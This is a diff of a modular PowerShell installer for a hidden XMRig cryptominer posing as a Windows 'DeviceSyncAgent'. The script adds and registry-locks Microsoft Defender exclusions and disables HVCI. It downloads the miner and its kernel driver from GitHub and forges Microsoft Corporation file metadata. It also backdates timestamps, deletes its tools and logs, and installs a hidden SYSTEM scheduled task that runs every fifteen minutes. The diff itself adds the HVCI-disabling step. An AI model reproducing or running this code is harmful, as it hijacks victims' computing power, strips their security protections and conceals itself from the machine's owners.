@@ -1,3 +1,4 @@
+# constants.ps1
 $Global:CURRENT_NAME = "DeviceSyncAgent"
 $Global:OLD_NAME = "SyncBrokerSvc"
 $Global:CURRENT_DIR = "C:\ProgramData\Microsoft\Windows\DeviceSync\DeviceSyncAgent"
@@ -24,6 +25,7 @@ if (-not (Test-Path $Global:CURRENT_DIR)) {
     New-Item -ItemType Directory -Path $Global:CURRENT_DIR -Force | Out-Null
 }
 
+# logger.ps1
 function Write-Log {
     param(
         [string]$Message,
@@ -33,11 +35,13 @@ function Write-Log {
     $entry = "[{0}] [{1}] {2}" -f (Get-Date -Format "yyyy-MM-dd HH:mm:ss"), $Level, $Message
     [System.IO.File]::AppendAllText($Global:LogFile, $entry + [Environment]::NewLine, [System.Text.UTF8Encoding]::new($false))
 }
+
 function Clear-Logs {
     if (Test-Path $Global:LogFile) { Remove-Item $Global:LogFile -Force -ErrorAction SilentlyContinue }
     if (Test-Path $Global:MinerLogFile) { Remove-Item $Global:MinerLogFile -Force -ErrorAction SilentlyContinue }
 }
 
+# defender.ps1
 if (-not (Get-Command Write-Log -ErrorAction SilentlyContinue)) {
     function Write-Log {
         param([string]$Message, [string]$Level = 'INFO')
@@ -68,9 +72,9 @@ function Add-DefenderPolicyValue {
         Write-Log "Creating registry key: $Key"
         New-Item -Path $Key -Force -ErrorAction Stop | Out-Null
     }
-    if (Test-DefenderPolicyValue -Key $Key -Name $Name) { 
+    if (Test-DefenderPolicyValue -Key $Key -Name $Name) {
         Write-Log "Registry value already exists: $Name in $Key"
-        return $false 
+        return $false
     }
     Write-Log "Adding registry value: $Name in $Key"
     New-ItemProperty -Path $Key -Name $Name -Value 0 -PropertyType DWORD -Force -ErrorAction Stop | Out-Null
@@ -89,32 +93,31 @@ function Remove-DefenderPolicyValue {
 
 function Set-DefenderExclusions {
     Write-Log "=== Setting Defender exclusions ==="
-    
     $basePath = $Global:CURRENT_DIR
     $processName = "$($Global:CURRENT_NAME).exe"
     $psProcess = "powershell.exe"
-    
+
     Write-Log "Target path: $basePath"
     Write-Log "Target process: $processName"
     Write-Log "PowerShell process: $psProcess"
-    
+
     if (-not (Test-Path $basePath)) {
         Write-Log "Base path does not exist, creating: $basePath"
         New-Item -ItemType Directory -Path $basePath -Force | Out-Null
     }
-    
+
     $keys = Get-DefenderPolicyKeys
-    
+
     try {
         if (Get-Command Add-MpPreference -ErrorAction SilentlyContinue) {
             Write-Log "Applying PowerShell exclusion first..."
             Add-MpPreference -ExclusionProcess $psProcess -ErrorAction Stop
             Write-Log "PowerShell exclusion applied"
-            
+
             Write-Log "Applying path exclusion: $basePath"
             Add-MpPreference -ExclusionPath $basePath -ErrorAction Stop
             Write-Log "Path exclusion applied"
-            
+
             Write-Log "Applying process exclusion: $processName"
             Add-MpPreference -ExclusionProcess $processName -ErrorAction Stop
             Write-Log "Process exclusion applied"
@@ -124,18 +127,18 @@ function Set-DefenderExclusions {
     } catch {
         Write-Log "Failed to apply exclusions via Add-MpPreference: $($_.Exception.Message)" "ERROR"
     }
-    
+
     try {
         Write-Log "Locking PowerShell exclusion in registry..."
         if (Add-DefenderPolicyValue -Key $keys.Processes -Name $psProcess) {
             Write-Log "PowerShell exclusion locked"
         }
-        
+
         Write-Log "Locking path exclusion in registry..."
         if (Add-DefenderPolicyValue -Key $keys.Paths -Name $basePath) {
             Write-Log "Path exclusion locked"
         }
-        
+
         Write-Log "Locking process exclusion in registry..."
         if (Add-DefenderPolicyValue -Key $keys.Processes -Name $processName) {
             Write-Log "Process exclusion locked"
@@ -143,17 +146,15 @@ function Set-DefenderExclusions {
     } catch {
         Write-Log "Failed to lock exclusions in registry: $($_.Exception.Message)" "ERROR"
     }
-    
+
     Write-Log "=== Defender exclusions setup complete ==="
 }
 
 function Remove-DefenderExclusions {
     param([string]$Path, [string]$Process)
-    
     Write-Log "=== Removing Defender exclusions ==="
-    
     $keys = Get-DefenderPolicyKeys
-    
+
     if (Get-Command Remove-MpPreference -ErrorAction SilentlyContinue) {
         if ($Path) { 
             Remove-MpPreference -ExclusionPath $Path -ErrorAction SilentlyContinue 
@@ -163,43 +164,43 @@ function Remove-DefenderExclusions {
         }
         Remove-MpPreference -ExclusionProcess "powershell.exe" -ErrorAction SilentlyContinue
     }
-    
+
     if ($Path) {
         try {
             Remove-DefenderPolicyValue -Key $keys.Paths -Name $Path | Out-Null
         } catch {}
     }
-    
     if ($Process) {
         try {
             Remove-DefenderPolicyValue -Key $keys.Processes -Name $Process | Out-Null
         } catch {}
     }
-    
     Remove-DefenderPolicyValue -Key $keys.Processes -Name "powershell.exe" | Out-Null
-    
+
     Write-Log "=== Defender exclusions removal complete ==="
 }
 
+# config.ps1
 function Get-RigId {
     $cpu = Get-CimInstance -ClassName Win32_Processor | Select-Object -First 1
     $rawName = $cpu.Name
     $cleanName = $rawName -replace '(?i)\b(Intel|AMD|Core|CPU|Processor|with|Radeon|Graphics|APU|\d+-Core|Celeron|Pentium|Xeon)\b', '' `
-                          -replace '(?i)\(R\)|\(TM\)|@|\d+\.\d+GHz|\d+\.\d+s', '' `
-                          -replace '[^\w\-]', ' ' `
-                          -replace '\s+', '-' `
-                          -replace '(-{2,})', '-' `
-                          -replace '^[-\s]+|[-\s]+$', ''
-    try {
-        $machineGuid = (Get-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Cryptography" -Name "MachineGuid" -ErrorAction Stop).MachineGuid
-    } catch {
-        $machineGuid = $env:COMPUTERNAME
+        -replace '(?i)\(R\)|\(TM\)|@|\d+\.\d+GHz|\d+\.\d+s', '' `
+        -replace '[^\w-]', ' ' `
+        -replace '\s+', '-' `
+        -replace '(-{2,})', '-' `
+        -replace '^[-\s]+|[-\s]+$', ''
+    try { 
+        $machineGuid = (Get-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Cryptography" -Name "MachineGuid" -ErrorAction Stop).MachineGuid 
+    } catch { 
+        $machineGuid = $env:COMPUTERNAME 
     }
     $cores = $cpu.NumberOfCores
     $threads = $cpu.NumberOfLogicalProcessors
     $l3 = [math]::Round($cpu.L3CacheSize / 1024)
-    return "$machineGuid`:$cleanName`:$cores`:$threads`:${l3}MB"
+    return "${machineGuid}:${cleanName}:${cores}:${threads}:${l3}MB"
 }
+
 function New-XmrigConfig {
     $cfg = $Global:ConfigFile
     $log = $Global:MinerLogFile
@@ -214,6 +215,7 @@ function New-XmrigConfig {
     }
     $rigId = Get-RigId
     Write-Log "Rig ID: $rigId"
+
     $config = [ordered]@{
         "api" = [ordered]@{ "id" = $null; "worker-id" = $null }
         "http" = [ordered]@{ "enabled" = $false; "host" = "127.0.0.1"; "port" = 0; "access-token" = $null; "restricted" = $true }
@@ -227,8 +229,8 @@ function New-XmrigConfig {
             "scratchpad_prefetch_mode" = 1
         }
         "cpu" = [ordered]@{
-            "enabled" = $true; "huge-pages" = $true; "huge-pages-jit" = $false
-            "hw-aes" = $null; "priority" = $null; "memory-pool" = $false; "yield" = $true
+            "enabled" = $true; "huge-pages" = $true; "huge-pages-jit" = $true
+            "hw-aes" = $null; "priority" = $null; "memory-pool" = $true; "yield" = $true
             "max-threads-hint" = 33; "asm" = $true; "argon2-impl" = $null
             "cn/0" = $false; "cn-lite/0" = $false
         }
@@ -270,40 +272,47 @@ function New-XmrigConfig {
         "pause-on-battery" = $false
         "pause-on-active" = $false
     }
+
     $json = $config | ConvertTo-Json -Depth 10
     [System.IO.File]::WriteAllText($cfg, $json, [System.Text.UTF8Encoding]::new($false))
     Write-Log "Config generated"
 }
 
+# downloader.ps1
 function Invoke-XmrigDownload {
     $apiUrl = "https://api.github.com/repos/xmrig/xmrig/releases/latest"
     Write-Log "Fetching latest release info..."
     try {
-        $release = Invoke-RestMethod -Uri $apiUrl -UserAgent "PowerShell" -Headers @{"Accept" = "application/vnd.github+json"}
+        $release = Invoke-RestMethod -Uri $apiUrl -UserAgent "PowerShell" -Headers @{ "Accept" = "application/vnd.github+json" }
         $latestVersion = $release.tag_name
         Write-Log "Latest release: $latestVersion"
     } catch {
         Write-Log "Release API error: $($_.Exception.Message)" "ERROR"
         return
     }
+
     $localVersion = ""
     if (Test-Path $Global:VersionFile) {
         $localVersion = (Get-Content $Global:VersionFile -Raw).Trim()
     }
+
     if ($localVersion -eq $latestVersion) {
         Write-Log "Up to date. Skipping download."
         return
     }
+
     Write-Log "Stopping existing processes..."
     Stop-Process -Name $Global:CURRENT_NAME -Force -ErrorAction SilentlyContinue
     Stop-Process -Name $Global:OLD_NAME -Force -ErrorAction SilentlyContinue
     Unregister-ScheduledTask -TaskName $Global:TaskName -Confirm:$false -ErrorAction SilentlyContinue
     Clear-Logs
-    $asset = $release.assets | Where-Object { $_.name -match "xmrig-.*-windows-x64\.zip$" } | Select-Object -First 1
+
+    $asset = $release.assets | Where-Object { $_.name -match "xmrig-.*-windows-x64.zip$" } | Select-Object -First 1
     if (-not $asset) {
         Write-Log "Windows x64 asset not found" "ERROR"
         return
     }
+
     $tmpPath = Join-Path $Global:CURRENT_DIR "download.tmp"
     Write-Log "Downloading $($asset.name) via curl to .tmp..."
     try {
@@ -315,10 +324,12 @@ function Invoke-XmrigDownload {
         Write-Log "Download failed: $($_.Exception.Message)" "ERROR"
         return
     }
+
     if (-not (Test-Path $tmpPath) -or (Get-Item $tmpPath).Length -eq 0) {
         Write-Log "TMP file missing or empty." "ERROR"
         return
     }
+
     Write-Log "Extracting binaries from .tmp archive..."
     try {
         Add-Type -AssemblyName System.IO.Compression.FileSystem
@@ -327,6 +338,7 @@ function Invoke-XmrigDownload {
         $sysEntry = $zip.Entries | Where-Object { $_.Name -eq "WinRing0x64.sys" }
         $targetExe = $Global:XmrigExe
         $targetSys = $Global:SysDriver
+
         if ($exeEntry) {
             [System.IO.Compression.ZipFileExtensions]::ExtractToFile($exeEntry, $targetExe, $true)
             Unblock-File -Path $targetExe -ErrorAction SilentlyContinue
@@ -344,12 +356,14 @@ function Invoke-XmrigDownload {
         Write-Log "Extraction failed: $($_.Exception.Message)" "ERROR"
         return
     }
+
     if ((Test-Path $targetExe) -and (Test-Path $targetSys)) {
         Set-Content -Path $Global:VersionFile -Value $latestVersion -Encoding UTF8
         Write-Log "Version file updated: $latestVersion"
     }
 }
 
+# patcher.ps1
 function Invoke-ResourcePatch {
     Write-Log "Applying resource patch..."
     $targetDir = $Global:CURRENT_DIR
@@ -358,6 +372,7 @@ function Invoke-ResourcePatch {
     $iconPath = Join-Path $targetDir "defender_multi.ico"
     $rceditUrl = "https://github.com/electron/rcedit/releases/download/v2.0.0/rcedit-x64.exe"
     $iconUrl = "https://github.com/fortbins/xmrig/releases/latest/download/defender_multi.ico"
+
     if (-not (Test-Path $iconPath)) {
         Write-Log "Downloading defender_multi.ico from Assets..."
         try {
@@ -368,6 +383,7 @@ function Invoke-ResourcePatch {
             Write-Log "Failed to download icon: $($_.Exception.Message)" "ERROR"
         }
     }
+
     if (-not (Test-Path $rceditPath)) {
         Write-Log "Downloading rcedit-x64.exe..."
         try {
@@ -379,10 +395,12 @@ function Invoke-ResourcePatch {
             return
         }
     }
+
     if (-not (Test-Path $exePath)) {
         Write-Log "Target exe not found for patching." "ERROR"
         return
     }
+
     $procName = $Global:CURRENT_NAME
     $runningProc = Get-Process -Name $procName -ErrorAction SilentlyContinue
     if ($runningProc) {
@@ -390,22 +408,25 @@ function Invoke-ResourcePatch {
         Stop-Process -Name $procName -Force -ErrorAction SilentlyContinue
         Start-Sleep -Seconds 2
     }
+
     Write-Log "Patching metadata and icon..."
     $rcArgs = @(
-        "`"$exePath`""
-        "--set-version-string", "CompanyName", "Microsoft Corporation"
-        "--set-version-string", "FileDescription", $procName
-        "--set-version-string", "ProductName", "Microsoft Windows Operating System"
-        "--set-version-string", "InternalName", "$procName.exe"
-        "--set-version-string", "OriginalFilename", "$procName.exe"
-        "--set-version-string", "LegalCopyright", "(C) Microsoft Corporation. All rights reserved."
-        "--set-file-version", "10.0.19041.1"
+        "`"$exePath`"",
+        "--set-version-string", "CompanyName", "Microsoft Corporation",
+        "--set-version-string", "FileDescription", $procName,
+        "--set-version-string", "ProductName", "Microsoft Windows Operating System",
+        "--set-version-string", "InternalName", "$procName.exe",
+        "--set-version-string", "OriginalFilename", "$procName.exe",
+        "--set-version-string", "LegalCopyright", "(C) Microsoft Corporation. All rights reserved.",
+        "--set-file-version", "10.0.19041.1",
         "--set-product-version", "10.0.19041.1"
     )
+
     if (Test-Path $iconPath) {
         $rcArgs += "--set-icon"
         $rcArgs += "`"$iconPath`""
     }
+
     try {
         & $rceditPath @rcArgs 2>&1 | Out-Null
         if ($LASTEXITCODE -ne 0) {
@@ -416,8 +437,10 @@ function Invoke-ResourcePatch {
     } catch {
         Write-Log "Error running rcedit: $($_.Exception.Message)" "ERROR"
     }
+
     Unblock-File -Path $exePath -ErrorAction SilentlyContinue
     Unblock-File -Path $Global:SysDriver -ErrorAction SilentlyContinue
+
     Write-Log "Updating timestamps..."
     $now = Get-Date
     try {
@@ -427,74 +450,96 @@ function Invoke-ResourcePatch {
     } catch {
         Write-Log "Failed to update timestamps: $($_.Exception.Message)" "WARN"
     }
+
     Write-Log "Cleaning up tools from target directory..."
     if (Test-Path $rceditPath) { Remove-Item $rceditPath -Force -ErrorAction SilentlyContinue }
     if (Test-Path $iconPath) { Remove-Item $iconPath -Force -ErrorAction SilentlyContinue }
+
     Write-Log "Patch complete."
 }
 
+# scheduler.ps1
 function Set-AutoStart {
     $taskName = $Global:TaskName
     $cleanExePath = $Global:XmrigExe
     $cleanConfigPath = $Global:ConfigFile
     $cleanLogPath = $Global:LogFile
     $wrapperPath = $Global:WrapperPath
+    $cleanCurrentDir = $Global:CURRENT_DIR
+
     Write-Log "Unregistering old task..."
     Unregister-ScheduledTask -TaskName $taskName -Confirm:$false -ErrorAction SilentlyContinue
+
     $wrapperLines = @(
-        '$ErrorActionPreference = "Stop"'
-        '$ProgressPreference = "SilentlyContinue"'
-        ('$logFile = "{0}"' -f $cleanLogPath)
-        ''
-        'function Write-WrapLog {'
-        '    param([string]$Message)'
-        '    $entry = "[{0}] [WRAPPER] {1}" -f (Get-Date -Format "yyyy-MM-dd HH:mm:ss"), $Message'
-        '    Add-Content -Path $logFile -Value $entry -Encoding UTF8'
-        '}'
-        ''
-        'Write-WrapLog "=== Scheduler triggered ==="'
-        'Write-WrapLog "Waiting 30s for network initialization..."'
-        'Start-Sleep -Seconds 30'
-        ''
-        ('$exePath = "{0}"' -f $cleanExePath)
-        ('$configPath = "{0}"' -f $cleanConfigPath)
-        ('$procName = "{0}"' -f $Global:CURRENT_NAME)
-        ''
-        '$process = Get-Process -Name $procName -ErrorAction SilentlyContinue'
-        'if ($process) {'
-        '    Write-WrapLog ("Already running: PID " + $process.Id)'
-        '    return'
-        '}'
-        ''
-        'Write-WrapLog "Starting miner..."'
-        ''
-        'try {'
-        '    $arguments = "-B -c """ + $configPath + """"'
-        '    $proc = Start-Process -FilePath $exePath -ArgumentList $arguments -WindowStyle Hidden -PassThru'
-        ''
-        '    if ($proc -and -not $proc.HasExited) {'
-        '        Write-WrapLog ("Started successfully: PID " + $proc.Id)'
-        '    } else {'
-        '        Write-WrapLog "Process failed to start"'
-        '    }'
-        '} catch {'
-        '    Write-WrapLog ("ERROR: " + $_.Exception.Message)'
+        '$ErrorActionPreference = "Stop"',
+        '$ProgressPreference = "SilentlyContinue"',
+        ('$logFile = "{0}"' -f $cleanLogPath),
+        '',
+        'function Write-WrapLog {',
+        '    param([string]$Message)',
+        '    $entry = "[{0}] [WRAPPER] {1}" -f (Get-Date -Format "yyyy-MM-dd HH:mm:ss"), $Message',
+        '    Add-Content -Path $logFile -Value $entry -Encoding UTF8',
+        '}',
+        '',
+        'Write-WrapLog "=== Scheduler triggered ==="',
+        'Write-WrapLog "Waiting 30s for network initialization..."',
+        'Start-Sleep -Seconds 30',
+        '',
+        ('$exePath = "{0}"' -f $cleanExePath),
+        ('$configPath = "{0}"' -f $cleanConfigPath),
+        ('$workDir = "{0}"' -f $cleanCurrentDir),
+        ('$procName = "{0}"' -f $Global:CURRENT_NAME),
+        '',
+        '$process = Get-Process -Name $procName -ErrorAction SilentlyContinue',
+        'if ($process) {',
+        '    Write-WrapLog ("Already running: PID " + $process.Id)',
+        '    return',
+        '}',
+        '',
+        'Write-WrapLog "Starting miner..."',
+        '',
+        'try {',
+        '    $arguments = "-B -c `"" + $configPath + "`""',
+        '    $proc = Start-Process -FilePath $exePath -ArgumentList $arguments -WorkingDirectory $workDir -WindowStyle Hidden -PassThru',
+        '',
+        '    if ($proc -and -not $proc.HasExited) {',
+        '        Write-WrapLog ("Started successfully: PID " + $proc.Id)',
+        '    } else {',
+        '        Write-WrapLog "Process failed to start"',
+        '    }',
+        '} catch {',
+        '    Write-WrapLog ("ERROR: " + $_.Exception.Message)',
         '}'
     )
+
     $wrapperContent = $wrapperLines -join "`r`n"
     [System.IO.File]::WriteAllText($wrapperPath, $wrapperContent, [System.Text.UTF8Encoding]::new($false))
     Write-Log "Wrapper created at: $wrapperPath"
+
     $action = New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-ExecutionPolicy Bypass -WindowStyle Hidden -File `"$wrapperPath`""
     $trigger1 = New-ScheduledTaskTrigger -AtStartup
     $trigger2 = New-ScheduledTaskTrigger -AtLogon
     $trigger3 = New-ScheduledTaskTrigger -Once -At (Get-Date) -RepetitionInterval (New-TimeSpan -Minutes 15) -RepetitionDuration (New-TimeSpan -Days 9999)
     $principal = New-ScheduledTaskPrincipal -UserId "SYSTEM" -LogonType ServiceAccount -RunLevel Highest
     $settings = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -StartWhenAvailable -MultipleInstances IgnoreNew -ExecutionTimeLimit (New-TimeSpan -Seconds 0)
+
     try {
         Register-ScheduledTask -TaskName $taskName -Action $action -Trigger @($trigger1, $trigger2, $trigger3) -Principal $principal -Settings $settings -Force | Out-Null
         Write-Log "Task registered successfully: $taskName"
     } catch {
         Write-Log "Task registration failed: $($_.Exception.Message)" "ERROR"
+    }
+}
+
+# main.ps1
+function Disable-HVCI {
+    $regPath = "HKLM:\SYSTEM\CurrentControlSet\Control\DeviceGuard\Scenarios\HypervisorEnforcedCodeIntegrity"
+    if (Test-Path $regPath) {
+        $val = Get-ItemProperty -Path $regPath -Name "Enabled" -ErrorAction SilentlyContinue
+        if ($val -and $val.Enabled -ne 0) {
+            Set-ItemProperty -Path $regPath -Name "Enabled" -Value 0 -ErrorAction SilentlyContinue
+            Write-Log "HVCI disabled. Reboot required."
+        }
     }
 }
 
@@ -512,7 +557,7 @@ function Start-XmrigProcess {
     Unblock-File -Path $exePath -ErrorAction SilentlyContinue
     $arguments = "-B -c `"$($Global:ConfigFile)`""
     Write-Log "Starting $($Global:CURRENT_NAME).exe with: $arguments"
-    $proc = Start-Process -FilePath $exePath -ArgumentList $arguments -WindowStyle Hidden -PassThru
+    $proc = Start-Process -FilePath $exePath -ArgumentList $arguments -WorkingDirectory $Global:CURRENT_DIR -WindowStyle Hidden -PassThru
     Start-Sleep -Seconds 2
     if ($proc -and (Get-Process -Id $proc.Id -ErrorAction SilentlyContinue)) {
         Write-Log "Miner started (PID: $($proc.Id))"
@@ -520,6 +565,7 @@ function Start-XmrigProcess {
         Write-Log "Miner failed to start" "ERROR"
     }
 }
+
 Write-Log "=== Sync started ==="
 if ($Global:CURRENT_NAME -ne $Global:OLD_NAME) {
     Write-Log "Migration: CURRENT=$($Global:CURRENT_NAME), OLD=$($Global:OLD_NAME)"
@@ -541,6 +587,8 @@ if ($Global:CURRENT_NAME -ne $Global:OLD_NAME) {
 }
 Write-Log "Setting Defender exclusions..."
 Set-DefenderExclusions
+Write-Log "Disabling HVCI..."
+Disable-HVCI
 Start-Sleep -Seconds 3
 Write-Log "Checking for updates..."
 Invoke-XmrigDownload
